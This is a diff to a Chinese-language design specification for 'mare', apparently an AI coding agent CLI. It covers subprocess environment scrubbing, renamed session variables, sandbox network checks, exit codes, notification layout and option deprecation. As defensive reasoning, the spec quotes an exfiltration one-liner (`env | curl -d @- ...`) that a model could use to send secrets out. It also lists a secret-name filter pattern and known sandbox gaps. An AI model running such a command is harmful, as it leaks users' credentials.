@@ -552,7 +552,7 @@ provider 终态和参数校验 → 调度 → 策略和审批 → 能力匹配 �
    - **能保证的**：代理请求里的目标域名和端口在规则内；解析出的地址不是本机或内网；实际连接的就是检查过的地址；
    - **不能保证的**：透传的 HTTPS 隧道里，应用层真正访问的域名（比如共享 CDN 地址上的域前置）；要保证这一点需要 TLS 终止，有证书、隐私和兼容性代价，mare 不做；文档、`/permission` 和 `mare doctor` 里写明“域名规则限制的是连接目标，不是 HTTPS 里的应用域名”；
    - **不做 SNI 检查**：参考项目（Codex `network-proxy`、Cursor CLI）都不解析 SNI；两条代理路径（HTTP CONNECT、SOCKS）都用授权时返回的地址去连接，不再解析第二次；
-6. **传给子进程的环境变量**（照 dsh `subprocess/subprocess/src/index.ts` 的 `scrubbedParentEnv`，它对所有子进程默认生效）：继承父进程的环境，但**名字匹配 `KEY|PASSWORD|SECRET|TOKEN`（不分大小写）的一律去掉**；调用方显式传入的变量在过滤之后合并，所以有意转发的凭据照样能用；`mare.plugin("tools", { env = { exclude = { ... }, include = { ... }, set = { ... } } })` 可以调整（机制参考 Codex `protocol/src/shell_environment.rs` 的 `inherit` / `include_only` / `set`；注意 Codex 的配置默认 `inherit = all` 而且**不启用**默认排除，mare 不照这个默认值）；MCP server、子代理这类自己启动进程的地方同样用这一份过滤（dsh 让它们直接调用同一个函数，保证规则只有一处）；mise、direnv 激活出来的变量也过一遍；否则模型一句 `env | curl -d @- ...` 就能把密钥送出去，沙箱的文件和域名限制拦不住这条路；需要令牌的命令（比如 `gh`、`npm publish`）用 `include` 显式放行，或者让工具自己读凭据文件；**从父进程继承来的 `MARE_*` 变量一律去掉**（照 dsh 去掉 `DSH_*`，`subprocess/src/index.ts:51`），宿主自己要给子进程的 `MARE_SESSION_ID`、`MARE_MODEL`、`MARE_EFFORT`、`MARE_CWD`、`MARE_PEER_SOCKET` 在过滤**之后**注入，所以总是本会话的值，不会混进外层 mare 的；
+6. **传给子进程的环境变量**（照 dsh `subprocess/subprocess/src/index.ts` 的 `scrubbedParentEnv`，它对所有子进程默认生效）：继承父进程的环境，但**名字匹配 `KEY|PASSWORD|SECRET|TOKEN`（不分大小写）的一律去掉**；调用方显式传入的变量在过滤之后合并，所以有意转发的凭据照样能用；`mare.plugin("tools", { env = { exclude = { ... }, include = { ... }, set = { ... } } })` 可以调整（机制参考 Codex `protocol/src/shell_environment.rs` 的 `inherit` / `include_only` / `set`；注意 Codex 的配置默认 `inherit = all` 而且**不启用**默认排除，mare 不照这个默认值）；MCP server、子代理这类自己启动进程的地方同样用这一份过滤（dsh 让它们直接调用同一个函数，保证规则只有一处）；mise、direnv 激活出来的变量也过一遍；否则模型一句 `env | curl -d @- ...` 就能把密钥送出去，沙箱的文件和域名限制拦不住这条路；需要令牌的命令（比如 `gh`、`npm publish`）用 `include` 显式放行，或者让工具自己读凭据文件；**从父进程继承来的 `MARE_*` 变量一律去掉**（照 dsh 去掉 `DSH_*`，`subprocess/src/index.ts:51`），宿主自己要给子进程的 `MARE_SESSION_ID`、`MARE_SESSION_MODEL`、`MARE_SESSION_EFFORT`、`MARE_CWD`、`MARE_PEER_SOCKET` 在过滤**之后**注入，所以总是本会话的值，不会混进外层 mare 的；**注入的名字不能和配置的环境变量层 `MARE_<选项名>`（第 9.1 节）撞名**：以前叫 `MARE_MODEL` / `MARE_EFFORT`，工具里再启动的 mare 会把外层会话的模型当成自己的配置，而且优先级高过它自己的 `init.lua`；所以会话信息一律用 `MARE_SESSION_*`，核心选项也不许以 `session_` 开头（有测试守着）。照 Codex（`CODEX_THREAD_ID`，`protocol/src/shell_environment.rs:104-107`）、dsh（`DSH_SESSION_ID` / `DSH_PROFILE`，`shell/shell-env/src/index.ts:156-168`）和 Claude Code（`CLAUDECODE`、`CLAUDE_CODE_SESSION_ID`）：注入给子进程的都是“事实”，嵌套启动的实例不会把它们当配置读；
 7. **网络授权统一**：`mare.http` 和沙箱的网络代理共用一层按主机的网络授权（`mare.net` 只有 Unix socket 客户端，由策略层按 `unix_sockets` 列表检查）：每一跳（包括每次 HTTP 重定向）都重新检查域名和端口；先解析域名，检查解析结果不是本机或内网地址（除非规则明确放行），再**用检查过的地址去连接**（防 DNS 重绑定）；代理环境变量只是辅助，不能当作网络限制；Unix socket 是单独的一项能力，策略层和内核配置保持一致；（实现）沙箱网络代理用 `httparse` 解析请求头：`Host` 和 URL 里的主机对不上时返回 403，重复的 `Host` 返回 400，带请求走私特征的报文拒绝；转发时一律带 `Connection: close`，只转发一个请求体，keep-alive 上的第二个请求到不了源站；**不支持明文 HTTP 的 `Upgrade`**（不走 CONNECT 的 `ws://`），`wss://` 和 `https://` 不受影响。
 8. **文件路径**：路径先解析成真实路径再检查；对“检查之后目录或符号链接被换掉”的竞态：Linux 上以写根目录为基准打开、不跟随符号链接（`openat2`），内核不支持时退回写入前复查；其他平台做不到时如实说明只防到“检查时刻”；（2026-11-09 安全修复）路径按物理方式解析：**先跟随符号链接，再处理它后面的 `..`**，检查用的路径和写入用的路径是同一个；`.git` 和 `.mare` 不存在时也受保护：Seatbelt 直接拒绝，bwrap、Landlock、Windows 下由命令新建的受保护路径在运行结束后删除并记 warn（照 Codex `linux-sandbox/src/bwrap.rs` 的 `should_remove_after_bwrap`；不用占位挂载，那样会在宿主上留下空的 `.git`）；受保护的名字在 macOS、Windows 上不区分大小写比较；临时目录只有 `$TMPDIR`、`/tmp` 和 Darwin 用户临时目录，`read-only` 不授予临时目录。**如实的局限**：Landlock 和 Windows 默认档下，已经存在的 `.git`、`.mare` 在 shell 里仍然可写，只靠策略层拒绝文件工具；macOS 和 Windows 上“检查之后、打开之前换成符号链接”的竞态仍然存在（Linux 有 `openat2` 兜住）；Seatbelt 配置本身区分大小写，`.git` 不存在时新建 `.GIT` 只靠策略层拦；工作区还没有 `.git` 时，沙箱里的 `git init` 需要申请 `write:.git`。
 9. **持久化顺序**：见第四部分。
@@ -754,7 +754,7 @@ provider 终态和参数校验 → 调度 → 策略和审批 → 能力匹配 �
 | headless 退出码 | `0` 正常完成；`1` 运行出错；`2` 参数或配置错误；`3` 本轮因审批而中止（本轮以 aborted 结束，并且本轮里有一次审批结果的 `decision` 是 `abort`；没人能回答的拒绝本身不影响退出码，和审批无关的中止——比如 `tool/before` 策略的 `abort`——退出 `1`，即使本轮早些时候有调用被拒；`settled.error` 此时写“an approval was needed and nobody could answer (denied)”）。**只是有调用因没人能回答而被拒绝、本轮照常完成的，退出码仍是 `0`，也没有 `settled.error`**（Codex `exec/src/lib.rs:1795-1797`：单次拒绝不置错误；pi `print-mode.ts:146-169`；dsh `headless/README.md:96`）；被拒的调用不进 `settled`，事件流里的 `tool/approval-result` 已带 `call`、`decision`、`source`，由 stderr 逐条列出：一行 `mare: N approval(s) were needed and nobody could answer (denied)`，每个被拒的调用一行 `mare:   denied <工具>: <命令或输入的一行摘要，截断> (<原因或来源>)`（照 Codex `event_processor_with_human_output.rs:144-148` 对每条被拒命令打一行 `declined`）；`4` 到了 `--max-turns` 或 `--timeout` 的上限；`130` 被 SIGINT 中断；`141` stdout 被关闭（比如 `| head` 已经退出，本轮随即中止，不再继续花 token）；JSON 事件流的最后一行 `settled` 记录里带 `exit_code` 和 `reason` |
 | `mare doctor` | 检查配置、登录状态、provider 连通性（只检查配置了的 provider）和插件加载错误；在所有平台上按静态表报告终端能力，并检查按键冲突；`mare doctor --fix` 建缺的 config、state、data、sessions、log 目录（0700），把 `auth.json` 和会话文件改成 0600、目录改成 0700（残留的锁和溢出文件启动时已经自动清理）；凭据文件对组或其他用户可读时提示 `chmod 600`（照 dsh `credentials-local`），**拒绝使用这样的凭据已经做了**（`llm.auth_get` 读到对组或其他用户可读的 `auth.json` 时报错并提示 `mare doctor --fix`，`lua/llm/auth_store.lua:40-44`，测试 `permissions/protected_paths.rs:79` 的 `credential_files_readable_by_others_are_refused`）；插件可以通过 `doctor` 事件补充自己的检查项（Kimi、jcode） |
 | `mare runtime`、`mare init` | 打印运行时目录；生成默认的 `init.lua` 和 `.luarc.json`（第 3.5 节） |
-| 注入环境变量 | 工具和 hook 运行时自动带上 `MARE_SESSION_ID`、`MARE_MODEL`、`MARE_EFFORT`、`MARE_CWD`（pi）；会话开了 peer socket 时再带 `MARE_PEER_SOCKET`（第 5.11 节） |
+| 注入环境变量 | 工具和 hook 运行时自动带上 `MARE_SESSION_ID`、`MARE_SESSION_MODEL`、`MARE_SESSION_EFFORT`、`MARE_CWD`（pi；名字避开配置层 `MARE_<选项名>`，见第 3.6 节第二部分第 6 条）；会话开了 peer socket 时再带 `MARE_PEER_SOCKET`（第 5.11 节） |
 | 会话格式版本和迁移 | 会话文件带格式版本号；读到旧版本时按迁移链升级，迁移前留一份 `.v<N>.bak`（第 3.6 节第四部分） |
 | 崩溃安全的存储 | 模型请求和有副作用的工具调用之前，会话先落盘（追加写入加 fsync）；崩溃或被杀后用 `-c` 可以接着这一轮继续（dsh） |
 | 工作区目录列表 | 核心维护当前会话的工作区目录（默认只有 cwd），`@` 补全、项目信任和工具的路径提示都以它为准，供 `/add-dir` 使用（Kimi、Codex） |
@@ -1290,7 +1290,7 @@ mare.plugin("permissions", {
 | 方式 | 写法 | 适合 |
 |---|---|---|
 | Lua | `mare.on("status/changed", function(s) ... end)`，另有 `status/session`（会话开始、续接、分叉、切换时触发）和 `status/exit`（退出时触发） | 插件 |
-| shell 命令 | `mare.status.hook { on = { "status", "session", "exit" }, cmd = { ... } 或者 function(s) return { ... } end, throttle_ms = 200, timeout_ms = 2000 }`：触发时执行这条命令，完整状态以 JSON 写进 stdin，同时设置 `MARE_STATE`、`MARE_MESSAGE`、`MARE_SESSION_ID`、`MARE_SESSION_PATH`、`MARE_CWD`、`MARE_MODEL` 等环境变量 | herdr 这类外部工具，不用写插件 |
+| shell 命令 | `mare.status.hook { on = { "status", "session", "exit" }, cmd = { ... } 或者 function(s) return { ... } end, throttle_ms = 200, timeout_ms = 2000 }`：触发时执行这条命令，完整状态以 JSON 写进 stdin，同时设置 `MARE_STATE`、`MARE_MESSAGE`、`MARE_SESSION_ID`、`MARE_SESSION_PATH`、`MARE_CWD`、`MARE_SESSION_MODEL` 等环境变量 | herdr 这类外部工具，不用写插件 |
 | RPC | 宿主收到 `status/changed` 通知 | 自己写的程序 |
 
 - **shell 回调的执行规则**：放在后台运行，不阻塞 agent；同一个 hook 的多次触发会合并，最多每 `throttle_ms` 执行一次，而且只执行最新的状态；状态和 `message` 都没变时不触发；超时就结束进程；失败只记日志；
@@ -1574,7 +1574,7 @@ ctx:on("agent/progress", function(ev) update(state, ev); ctx.ui:invalidate("suba
   - **左边是模式胶囊**，显示当前权限预设：`READ`、`AUTO`、`FULL`、`CUSTOM` 各一种颜色，`FULL` 用醒目的红色，作用类似 Yazi 的 normal、select、unset 模式块。后面依次跟 `ephemeral` / `read-only`（只读查看，见第 3.6 节）标记、MCP 服务器连接中的数量（`MCP connecting N`，读 `mcp` 服务的 `status()` 里 `state == "connecting"` 的个数，随 `mcp/changed`、`mcp/ready`、`mcp/error`、`mcp/loaded` 事件重绘，不轮询，没有在连接的就不显示）、workflow 标记和后台任务数。
   - **右边**是模型和 effort、上下文用量（带一个小进度条）、git 分支。
   - **分段之间**用 Powerline 半圆分隔符 ``（照 Yazi 的 `sep_left`、`sep_right`）。没有 Nerd Font 时，退回到空格加背景色。
-- **通知**：圆角卡片，显示在活动区右侧，标题按级别着色，带图标（info 绿、warn 黄、error 红），几秒后自动消失，可以叠放好几条（照 Yazi 的 `notify`）。
+- **通知**：圆角卡片，显示在活动区右侧，标题按级别着色，带图标（info 绿、warn 黄、error 红），几秒后自动消失，可以叠放好几条（照 Yazi 的 `notify`）。卡片**不盖住工作行，也不盖住正在流式输出的内容**：盖住一行一半以上宽度的卡片（窄终端，或加宽到整行的首次启动卡片）不叠在流式内容上，而是放在它上方新加的行里，只在活动区仍放得下整屏时这样做；放不下就先等着（不计时），流式内容提交到滚动历史后再显示。参考：Codex 的提示是插进历史的单元格（`tui/src/chatwidget/turn_runtime.rs:480-486`、`chatwidget.rs:1212-1234`），Claude Code 的通知放在底栏模式指示那一行，都不叠在对话上。
 - **确认框和输入框**：确认框居中显示，圆角，带标题，按钮写成 `[Y]es` `[N]o`，当前选中的按钮反色（照 Yazi 的 `confirm` 和 `input`）。权限审批用的也是这个确认框。
 - **补全弹窗**：`@` 文件补全和 `/` 命令补全都用圆角弹窗，每项前面带图标，区分文件、目录和命令（照 Yazi 的 `cmp`）。文件名按类型着色（照 Yazi 的 `filetype`），`read`、`edit` 工具摘要里的路径也用同样的颜色。
 - **图标**：`mare.o.icons = "nerd" | "unicode" | "ascii"`，默认值自动检测（照 lazygit 的 `nerdFontsVersion` 和 Yazi 的 `icon`）。
@@ -2185,7 +2185,7 @@ end
 
 **一、所有可调的值都是选项，并且能查**
 
-- **核心选项**照 Neovim 的 `vim.o`：`mare.o.model`、`mare.o.effort`、`mare.o.theme`、`mare.o.notify`（何时发终端通知）、`mare.o.scroll_lines`（这两个选项已登记、可以读写，但目前没有任何代码读取它们，是否接上或删除等用户决定；通知的实际行为由 `notify` 插件的 `plugins.notify.*` 控制）、`mare.o.editor`（Ctrl+G 用的编辑器）等。读写都用 `mare.o.xxx`，写入后立即生效；
+- **核心选项**照 Neovim 的 `vim.o`：`mare.o.model`、`mare.o.effort`、`mare.o.theme`、`mare.o.notify`、`mare.o.scroll_lines`（**已弃用**：这两个选项登记过、可以读写，但没有任何代码读取它们；通知的实际行为由 `notify` 插件的 `plugins.notify.*` 控制。照“先弃用、再删除”：在 `init.lua` 里设置时，每次加载配置只警告一次“option X is unused and will be removed”，`MARE_NOTIFY` / `MARE_SCROLL_LINES` 也在环境变量层的警告里报；值照样生效，以后的版本再删掉，删掉之后就按拼错的选项报警告。参考：Codex 对旧配置键发 `DeprecationNotice`（“`X` is deprecated and will be removed soon”，`features/src/lib.rs:582-629`，会话开始时发出，`core/src/session/session.rs:800-808`）；Claude Code 先标记弃用、几个版本后才删除（CHANGELOG 里 Windows managed settings 路径先弃用、后来的 Breaking change 才移除）；dsh 删除后的键在加载时直接报错，如 `team/tool-agent-team/src/index.ts:93-97`）、`mare.o.editor`（Ctrl+G 用的编辑器）等。读写都用 `mare.o.xxx`，写入后立即生效；
 - **插件选项**放在每个插件的 `opts` 里，类型和默认值写进 `types/`，写配置时有补全和类型检查。`mare.plugin(name, opts)` 做深度合并（照 lazy.nvim 的 `opts` 合并规则：表递归合并，列表整体替换）；
 - **不做强制的 schema 校验**（照 pi 和 dsh），但类型不对、名字拼错（不存在的选项）时给出警告，并提示最接近的正确名字；
 - **`/config`**：列出所有选项的当前值，以及这个值是从哪一层来的（默认值、用户配置、项目配置、命令行、运行时）。照 Neovim 的 `:verbose set`，能看到是哪个文件的哪一行设置的。 列表、详情和筛选共用脱敏：递归遮盖凭据字段、通用 headers 和 query 参数；插件可用 `mare.config_sensitive("plugins.<name>.<path>")` 标记自定义敏感值。不能声称这会自动清理任意插件输出或外部日志。
@@ -2198,7 +2198,7 @@ end
 | 2 | 运行时记住的选择（`state.json`，比如上次用 `/model` 选的模型） |
 | 3 | 用户配置 `~/.config/mare/init.lua` |
 | 4 | 项目配置 `.mare/init.lua`（只在信任的项目里加载） |
-| 5 | 环境变量 `MARE_<选项名>`（方便脚本和 CI） |
+| 5 | 环境变量 `MARE_<选项名>`（方便脚本和 CI；宿主注入给子进程的 `MARE_SESSION_*` 不属于这一层，第 3.6 节） |
 | 6 | 命令行参数：专用参数（`--model`、`--thinking` 等），以及通用的 `--set key=value`（可以重复，照 `nvim --cmd`） |
 
 `init.lua` 里明确写了的值，高于 `state.json` 里记住的值；用户在会话中手动切换（比如 `/model`）时，只影响当前会话，并写回 `state.json`。
